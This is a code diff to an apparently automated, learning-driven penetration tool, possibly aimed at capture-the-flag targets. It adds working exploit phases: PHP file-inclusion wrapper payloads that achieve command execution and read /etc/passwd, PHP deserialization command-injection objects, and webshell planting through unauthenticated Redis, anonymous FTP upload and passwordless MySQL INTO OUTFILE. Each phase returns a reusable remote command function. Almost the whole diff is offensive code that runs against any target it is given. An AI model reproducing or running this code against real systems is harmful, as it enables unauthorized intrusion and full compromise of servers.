@@ -37,6 +37,10 @@ ENDPOINTS = [
     '/cgi-bin/debug', '/cgi-bin/.debug', '/cgi-bin/.mgmt',
     '/.backup/', '/.env', '/robots.txt', '/flag.txt',
     '/uploads/', '/.htaccess', '/server-status',
+    # PHP endpoints
+    '/ping.php', '/lookup.php', '/info.php', '/page.php', '/view.php',
+    '/api.php', '/status.php', '/index.php', '/config.php',
+    '/.backup/config.php.bak', '/.backup/config.bak',
 ]
 
 AUTH_PARAM_NAMES = ['auth', 'token', 'key', 'role', 'admin', 'debug',
@@ -675,6 +679,267 @@ async def run_attack(target, port, meta, distiller, use_ai=True, cycle_num=0):
                                                 }
                     except:
                         pass
+
+    # ── PHASE 8: PHP LFI WRAPPERS (Path Traversal Specialist) ──
+    php_eps = [ep for ep in live if ep.endswith('.php') and 'info' not in ep and 'status' not in ep]
+    if php_eps:
+        s(f'PHP LFI/wrapper testing on {len(php_eps)} endpoints...', '96')
+        path_spec = meta.specialists['path']
+        lfi_payloads = [
+            ('data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==', 'data_wrapper'),
+            ('php://input', 'php_input_wrapper'),
+            ('php://filter/convert.base64-encode/resource=/etc/passwd', 'php_filter_wrapper'),
+            ('../../../etc/passwd', 'direct_traversal'),
+            ('expect://id', 'expect_wrapper'),
+        ]
+        lfi_params = ['p', 'page', 'file', 'template', 'include', 'path', 'view', 'doc', 'f']
+
+        for ep in php_eps:
+            for param in lfi_params:
+                for payload, technique in lfi_payloads:
+                    try:
+                        enc = urllib.parse.quote(payload)
+                        if technique == 'php_input_wrapper':
+                            # POST body with PHP code
+                            st, body, _ = await _http_request(target, port,
+                                f'{ep}?{param}={enc}', method='POST',
+                                body="<?php system('id'); ?>", timeout=5,
+                                headers={'Content-Type': 'application/x-www-form-urlencoded'})
+                        else:
+                            st, body, _ = await _http_request(target, port,
+                                f'{ep}?{param}={enc}', timeout=5)
+
+                        rce = 'uid=' in body and 'gid=' in body
+                        has_passwd = 'root:' in body and '/bin/' in body
+                        fitness = score_response(st, body)
+
+                        p_ctx = AttackContext(target=target, port=port)
+                        p_state = path_spec.get_specialist_state_key(p_ctx)
+                        reward = 10.0 if rce else (8.0 if has_passwd else fitness * 5 - 1)
+                        path_spec.update_q_value(p_state, technique, reward, p_state)
+
+                        if rce:
+                            path_spec.success_history.append(True)
+                            s(f'RCE via LFI! {technique} on {ep}?{param}=', '91')
+                            elapsed = time.time() - start
+
+                            if technique == 'php_input_wrapper':
+                                def _mk_lfi_post(t, p, e, pa):
+                                    async def fn(cmd):
+                                        await _http_request(t, p,
+                                            f'{e}?{pa}=php://input', method='POST',
+                                            body=f"<?php system('{cmd}'); ?>", timeout=5,
+                                            headers={'Content-Type': 'application/x-www-form-urlencoded'})
+                                    return fn
+                                exec_fn = _mk_lfi_post(target, port, ep, param)
+                            else:
+                                def _mk_lfi_data(t, p, e, pa):
+                                    async def fn(cmd):
+                                        import base64
+                                        php = f"<?php system('{cmd}'); ?>"
+                                        b64 = base64.b64encode(php.encode()).decode()
+                                        enc = urllib.parse.quote(f'data://text/plain;base64,{b64}')
+                                        await _http_request(t, p, f'{e}?{pa}={enc}', timeout=5)
+                                    return fn
+                                exec_fn = _mk_lfi_data(target, port, ep, param)
+
+                            path_spec.specialty_knowledge['working_lfi'] = {
+                                'endpoint': ep, 'param': param, 'technique': technique
+                            }
+                            return {
+                                'time': elapsed, 'specialist': 'path',
+                                'technique': technique,
+                                'param': param, 'endpoint': ep, 'steps': step[0],
+                                'chain': f'path:{technique} on {ep}?{param}=',
+                                'auth_bypass': '',
+                                'exec_fn': exec_fn,
+                                'ai_plan': ai_plan,
+                            }
+                    except:
+                        pass
+
+    # ── PHASE 9: PHP DESERIALIZATION (Deser Specialist) ──
+    deser_eps = [ep for ep in live if 'api' in ep.lower()]
+    if deser_eps:
+        s(f'PHP deserialization testing on {len(deser_eps)} endpoints...', '96')
+        deser_spec = meta.specialists['deser']
+        import base64
+
+        # Check for serialization hints in responses
+        for ep in deser_eps:
+            body_sample = live[ep].get('body_sample', '') if isinstance(live[ep], dict) else str(live[ep])
+            if 'serial' in body_sample.lower() or 'debug' in body_sample.lower() or 'data' in body_sample.lower():
+                s(f'  Potential deser target: {ep}', '93')
+
+                # Try deserialization payloads
+                deser_payloads = []
+                # PHP AdminAction class (common CTF pattern)
+                for cmd in ['id', 'whoami', 'cat /etc/passwd']:
+                    obj = f'O:11:"AdminAction":1:{{s:3:"cmd";s:{len(cmd)}:"{cmd}";}}'
+                    deser_payloads.append((obj, 'php_unserialize'))
+                    deser_payloads.append((base64.b64encode(obj.encode()).decode(), 'php_unserialize_b64'))
+                # Generic stdClass
+                deser_payloads.append(('O:8:"stdClass":0:{}', 'probe_deserializer'))
+
+                for param in ['data', 'payload', 'object', 'input', 'serialized', 'obj']:
+                    for action_val in ['debug', 'deserialize', 'process', 'load', 'exec', '']:
+                        for payload, technique in deser_payloads:
+                            try:
+                                enc = urllib.parse.quote(payload)
+                                action_str = f'action={action_val}&' if action_val else ''
+                                url = f'{ep}?{action_str}{param}={enc}'
+                                st, body, _ = await _http_request(target, port, url, timeout=5)
+                                rce = 'uid=' in body and 'gid=' in body
+
+                                d_ctx = AttackContext(target=target, port=port)
+                                d_state = deser_spec.get_specialist_state_key(d_ctx)
+                                reward = 10.0 if rce else -0.5
+                                deser_spec.update_q_value(d_state, technique, reward, d_state)
+
+                                if rce:
+                                    deser_spec.success_history.append(True)
+                                    s(f'RCE via deserialization! {ep}?{action_str}{param}=', '91')
+                                    elapsed = time.time() - start
+
+                                    def _mk_deser(t, p, e, pa, act):
+                                        async def fn(cmd):
+                                            obj = f'O:11:"AdminAction":1:{{s:3:"cmd";s:{len(cmd)}:"{cmd}";}}'
+                                            b64 = base64.b64encode(obj.encode()).decode()
+                                            enc = urllib.parse.quote(b64)
+                                            a = f'action={act}&' if act else ''
+                                            await _http_request(t, p, f'{e}?{a}{pa}={enc}', timeout=5)
+                                        return fn
+
+                                    deser_spec.specialty_knowledge['working_deser'] = {
+                                        'endpoint': ep, 'param': param, 'action': action_val,
+                                        'class': 'AdminAction',
+                                    }
+                                    return {
+                                        'time': elapsed, 'specialist': 'deser',
+                                        'technique': technique,
+                                        'param': param, 'endpoint': ep, 'steps': step[0],
+                                        'chain': f'deser:{technique} on {ep}?action={action_val}&{param}=',
+                                        'auth_bypass': '',
+                                        'exec_fn': _mk_deser(target, port, ep, param, action_val),
+                                        'ai_plan': ai_plan,
+                                    }
+                            except:
+                                pass
+
+    # ── PHASE 10: SERVICE EXPLOITS (Redis, FTP, MySQL) ──
+    s('Checking service exploits (Redis, FTP, MySQL)...', '96')
+    import socket
+
+    # Redis exploit
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(3)
+        sock.connect((target, 6379))
+        sock.send(b'PING\r\n')
+        resp = sock.recv(1024)
+        if b'PONG' in resp:
+            s('  Redis OPEN — writing webshell...', '93')
+            cmds = [
+                b'CONFIG SET dir /var/www/html/\r\n',
+                b'CONFIG SET dbfilename ares_shell.php\r\n',
+                b'SET shell "<?php system($_GET[\'c\']); ?>"\r\n',
+                b'SAVE\r\n',
+            ]
+            for cmd in cmds:
+                sock.send(cmd)
+                sock.recv(1024)
+            sock.close()
+
+            # Wait for file write and test
+            import asyncio
+            await asyncio.sleep(1)
+            st, body, _ = await _http_request(target, port, '/ares_shell.php?c=id', timeout=5)
+            if 'uid=' in body:
+                s('RCE via Redis webshell!', '91')
+                elapsed = time.time() - start
+                brute_spec = meta.specialists['brute']
+                brute_spec.success_history.append(True)
+                brute_spec.specialty_knowledge['redis_exploit'] = True
+                return {
+                    'time': elapsed, 'specialist': 'brute',
+                    'technique': 'redis_webshell',
+                    'param': 'c', 'endpoint': '/ares_shell.php', 'steps': step[0],
+                    'chain': 'redis:unauth -> CONFIG SET dir -> webshell -> cmdi',
+                    'auth_bypass': 'redis:6379 no auth',
+                    'exec_fn': make_exec(target, port, '/ares_shell.php', 'c'),
+                    'ai_plan': ai_plan,
+                }
+        sock.close()
+    except:
+        pass
+
+    # FTP exploit
+    try:
+        import ftplib
+        ftp = ftplib.FTP()
+        ftp.connect(target, 21, timeout=5)
+        ftp.login('anonymous', '')
+        s('  FTP anonymous login OK — uploading webshell...', '93')
+        import io
+        shell_content = io.BytesIO(b"<?php system($_GET['c']); ?>")
+        ftp.storbinary('STOR ares_ftp_shell.php', shell_content)
+        ftp.quit()
+
+        import asyncio
+        await asyncio.sleep(1)
+        st, body, _ = await _http_request(target, port, '/ares_ftp_shell.php?c=id', timeout=5)
+        if 'uid=' in body:
+            s('RCE via FTP webshell upload!', '91')
+            elapsed = time.time() - start
+            brute_spec = meta.specialists['brute']
+            brute_spec.success_history.append(True)
+            brute_spec.specialty_knowledge['ftp_exploit'] = True
+            return {
+                'time': elapsed, 'specialist': 'brute',
+                'technique': 'ftp_webshell',
+                'param': 'c', 'endpoint': '/ares_ftp_shell.php', 'steps': step[0],
+                'chain': 'ftp:anonymous -> upload webshell -> cmdi',
+                'auth_bypass': 'ftp:anonymous',
+                'exec_fn': make_exec(target, port, '/ares_ftp_shell.php', 'c'),
+                'ai_plan': ai_plan,
+            }
+    except:
+        pass
+
+    # MySQL exploit
+    try:
+        import subprocess
+        result = subprocess.run(
+            ['mysql', '-h', target, '-u', 'root', '--skip-password', '-e',
+             "SELECT 'test_ares_mysql_connection';"],
+            capture_output=True, text=True, timeout=10)
+        if 'test_ares_mysql_connection' in result.stdout:
+            s('  MySQL root no-password OK — writing webshell...', '93')
+            subprocess.run(
+                ['mysql', '-h', target, '-u', 'root', '--skip-password', '-e',
+                 "SELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE '/var/www/html/ares_mysql_shell.php';"],
+                capture_output=True, text=True, timeout=10)
+
+            import asyncio
+            await asyncio.sleep(1)
+            st, body, _ = await _http_request(target, port, '/ares_mysql_shell.php?c=id', timeout=5)
+            if 'uid=' in body:
+                s('RCE via MySQL INTO OUTFILE!', '91')
+                elapsed = time.time() - start
+                sqli_spec = meta.specialists['sqli']
+                sqli_spec.success_history.append(True)
+                sqli_spec.specialty_knowledge['mysql_outfile'] = True
+                return {
+                    'time': elapsed, 'specialist': 'sqli',
+                    'technique': 'mysql_outfile',
+                    'param': 'c', 'endpoint': '/ares_mysql_shell.php', 'steps': step[0],
+                    'chain': 'mysql:root_nopass -> INTO OUTFILE webshell -> cmdi',
+                    'auth_bypass': 'mysql:root no password',
+                    'exec_fn': make_exec(target, port, '/ares_mysql_shell.php', 'c'),
+                    'ai_plan': ai_plan,
+                }
+    except:
+        pass
 
     s(f'No RCE after {step[0]} steps', '91')
     return None
